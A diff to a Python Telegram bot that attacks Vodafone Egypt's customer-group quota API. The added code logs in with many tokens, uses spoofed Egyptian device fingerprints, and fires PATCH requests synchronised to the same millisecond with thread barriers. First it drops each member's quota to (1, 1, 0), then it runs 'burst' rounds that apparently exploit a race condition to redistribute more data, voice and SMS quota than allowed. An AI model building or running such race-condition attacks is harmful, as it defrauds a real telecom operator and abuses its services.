@@ -45,6 +45,8 @@ NEED_SUCCESS = 2            # الحد الأدنى للنجاح المطلوب 
 PRE_LAUNCH_WAIT = 5         # العد التنازلي قبل الضربة
 REFRESH_EVERY_ROUNDS = 3    # تجديد التوكنات كل 3 محاولات
 
+RESET_QUOTA = {'mi': '1', 'voice': '1', 'sms': '0'}
+
 # ==================== بصمات أجهزة مصرية ====================
 EGYPT_DEVICE_PROFILES = [
     {"ua": "okhttp/4.12.0", "x-dev": "Xiaomi 25098RA98G", "ver": "2026.8.1.1", "build": "1198", "os": "16"},
@@ -83,7 +85,7 @@ LOGIN_URL     = "https://mobile.vodafone.com.eg/auth/realms/vf-realm/protocol/op
 MOBILE_CG_URL = "https://mobile.vodafone.com.eg/services/dxl/cg/customerGroupAPI/customerGroup"
 WEB_CG_URL    = "https://web.vodafone.com.eg/services/dxl/cg/customerGroupAPI/customerGroup"
 
-ASK_OWNER, ASK_PASSWORD, ASK_MEMBERS, ASK_QUOTA = range(4)
+ASK_OWNER, ASK_PASSWORD, ASK_MEMBERS, ASK_QUOTA, ASK_RESET_FIRST = range(5)
 USER_DATA = {}
 ACTIVE_RUNS = {}
 
@@ -354,6 +356,91 @@ def build_headers(source_type, token_info, owner):
         cookies = {'GUEST_LANGUAGE_ID': 'ar_EG', 'firstLogin': 'true', 'msisdn': owner, 'countryCode': 'EG'}
         return h, WEB_CG_URL, cookies, "🌐 ويب (مصر)"
 
+# ==================== RESET QUOTA TO (1, 1, 0) IN SAME MILLISECOND ====================
+def reset_members_to_one(owner, members, tokens, stop_event, log):
+    if not members:
+        return True
+
+    log(f"⚡ تجهيز تنزيل {len(members)} عضو إلى (1م | 1د | 0ر) في نفس الملي ثانية...")
+    prepared_items = []
+
+    for idx, member in enumerate(members):
+        if stop_event and stop_event.is_set():
+            for item in prepared_items:
+                item[4].close()
+            return False
+
+        tok_info = tokens[idx % len(tokens)]
+        src = 'mobile' if idx % 2 == 0 else 'web'
+        headers, url, cookies, platform = build_headers(src, tok_info, owner)
+        payload_json = json.dumps(
+            build_redistribute_payload(
+                owner, member, RESET_QUOTA['mi'], RESET_QUOTA['voice'], RESET_QUOTA['sms']
+            ),
+            separators=(",", ":")
+        )
+
+        sess = build_tuned_session(2)
+        req = requests.Request("PATCH", url, data=payload_json, headers=headers, cookies=cookies)
+        prepared = sess.prepare_request(req)
+        prepared_items.append((idx, member, platform, sess, prepared))
+
+    n_shots = len(prepared_items)
+    barrier = threading.Barrier(n_shots)
+    launch_mono = time.monotonic() + 0.05
+    results = []
+    results_lock = threading.Lock()
+
+    def worker(idx, member, platform, sess, prepared):
+        try:
+            barrier.wait(timeout=5)
+        except threading.BrokenBarrierError:
+            pass
+
+        if not sync_wait(launch_mono, stop_event) or (stop_event and stop_event.is_set()):
+            sess.close()
+            return
+
+        try:
+            r = sess.send(prepared, timeout=25)
+            res = {
+                'idx': idx,
+                'member': member,
+                'platform': platform,
+                'ok': r.status_code in (200, 201),
+                'code': r.status_code
+            }
+        except Exception:
+            res = {
+                'idx': idx,
+                'member': member,
+                'platform': platform,
+                'ok': False,
+                'code': None
+            }
+        finally:
+            sess.close()
+
+        with results_lock:
+            results.append(res)
+
+    log("🚀 إطلاق التنزيل الفوري الآن!")
+    threads = [threading.Thread(target=worker, args=item, daemon=True) for item in prepared_items]
+    for t in threads:
+        t.start()
+    for t in threads:
+        t.join(timeout=30)
+
+    results.sort(key=lambda x: x['idx'])
+    for r in results:
+        mark = "✅" if r['ok'] else "❌"
+        code_txt = f" ({r['code']})" if r.get('code') else ""
+        log(f"📉 {mark} {r['member']} [{r['platform']}]{code_txt}")
+
+    ok_count = sum(1 for r in results if r['ok'])
+    log(f"⚡ انتهى التنزيل الفوري: نجح {ok_count}/{n_shots}.")
+    return not (stop_event and stop_event.is_set())
+
 # ==================== THE 8-SHOT BURST ROUND ====================
 def launch_8_requests(owner, members, quota_data, tokens, stop_event, log):
     if len(tokens) < TOKENS_TARGET:
@@ -441,7 +528,7 @@ def launch_8_requests(owner, members, quota_data, tokens, stop_event, log):
     return len(successes)
 
 # ==================== ENGINE ====================
-def run_engine(owner, password, members, quota_data, view: LiveView, stop_event):
+def run_engine(owner, password, members, quota_data, reset_first, view: LiveView, stop_event):
     def log(m):
         view.log(m)
 
@@ -456,6 +543,13 @@ def run_engine(owner, password, members, quota_data, view: LiveView, stop_event)
         return
 
     log(f"✅ اكتملت الـ {TOKENS_TARGET} توكنات بنجاح!")
+
+    if reset_first:
+        view.set_status("⚡ تنزيل نسبة الأعضاء إلى (1, 1, 0) في نفس الملي ثانية...")
+        if not reset_members_to_one(owner, members, tokens, stop_event, log):
+            view.set_status("🛑 *تم الإيقاف*")
+            view.finalize('stopped')
+            return
 
     round_no = 0
     rounds_with_current_tokens = 0
@@ -537,6 +631,14 @@ async def got_members(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text("ادخل الكوتا (MI Voice SMS) مفصولين بمسافة:")
     return ASK_QUOTA
 
+def build_reset_choice_keyboard():
+    return InlineKeyboardMarkup([
+        [
+            InlineKeyboardButton("📉 نعم، نزّل لـ (1, 1, 0) الأول", callback_data="reset_yes"),
+            InlineKeyboardButton("▶️ لا، ابدأ مباشرة", callback_data="reset_no"),
+        ]
+    ])
+
 async def got_quota(update: Update, context: ContextTypes.DEFAULT_TYPE):
     text = update.message.text.strip().split()
     if len(text) != 3:
@@ -544,22 +646,46 @@ async def got_quota(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return ASK_QUOTA
 
     uid = update.effective_user.id
+    USER_DATA[uid]['quota'] = {'mi': text[0], 'voice': text[1], 'sms': text[2]}
+    await update.message.reply_text(
+        "هل تريد تنزيل نسبة الأعضاء إلى `(1م | 1د | 0ر)` قبل البدء بنفس فكرة التقسيم؟",
+        parse_mode=ParseMode.MARKDOWN,
+        reply_markup=build_reset_choice_keyboard()
+    )
+    return ASK_RESET_FIRST
+
+async def got_reset_choice(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    q = update.callback_query
+    await q.answer()
+    reset_first = (q.data == "reset_yes")
+
+    uid = q.from_user.id
     prev_ev = ACTIVE_RUNS.get(uid)
     if prev_ev:
         prev_ev.set()
 
     data = USER_DATA.get(uid, {})
+    quota = data.get('quota', {'mi': '0', 'voice': '0', 'sms': '0'})
     stop_event = threading.Event()
     ACTIVE_RUNS[uid] = stop_event
     context.user_data['stop_event'] = stop_event
     loop = asyncio.get_running_loop()
 
-    msg = await update.message.reply_text("🚀 جاري التجهيز...", reply_markup=build_stop_keyboard())
+    try:
+        await q.message.edit_text(
+            f"🚀 جاري التجهيز... (تنزيل النسبة أولاً: {'نعم' if reset_first else 'لا'})",
+            reply_markup=build_stop_keyboard()
+        )
+        msg = q.message
+    except Exception:
+        msg = await q.message.reply_text("🚀 جاري التجهيز...", reply_markup=build_stop_keyboard())
+
     view = LiveView(msg, loop, 20)
     view.set_header(
         f"👤 الأونر: `{data['owner']}`\n"
         f"👥 الأعضاء: `{len(data['members'])}`\n"
-        f"📦 الكوتا: {text[0]}م | {text[1]}د | {text[2]}ر\n"
+        f"📦 الكوتا: {quota['mi']}م | {quota['voice']}د | {quota['sms']}ر\n"
+        f"📉 تنزيل لـ (1,1,0) أولاً: `{'نعم' if reset_first else 'لا'}`\n"
         f"🎯 شرط التوقف للنجاح: ≥ {NEED_SUCCESS} طلبات"
     )
     view.set_status("⏳ جاري التنفيذ...")
@@ -571,7 +697,8 @@ async def got_quota(update: Update, context: ContextTypes.DEFAULT_TYPE):
             data['owner'],
             data['password'],
             data['members'],
-            {'mi': text[0], 'voice': text[1], 'sms': text[2]},
+            quota,
+            reset_first,
             view,
             stop_event
         ),
@@ -604,6 +731,7 @@ def main():
             ASK_PASSWORD: [MessageHandler(filters.TEXT & ~filters.COMMAND, got_password)],
             ASK_MEMBERS: [MessageHandler(filters.TEXT & ~filters.COMMAND, got_members)],
             ASK_QUOTA: [MessageHandler(filters.TEXT & ~filters.COMMAND, got_quota)],
+            ASK_RESET_FIRST: [CallbackQueryHandler(got_reset_choice, pattern="^reset_(yes|no)$")],
         },
         fallbacks=[CommandHandler("cancel", cancel_cmd)],
     )
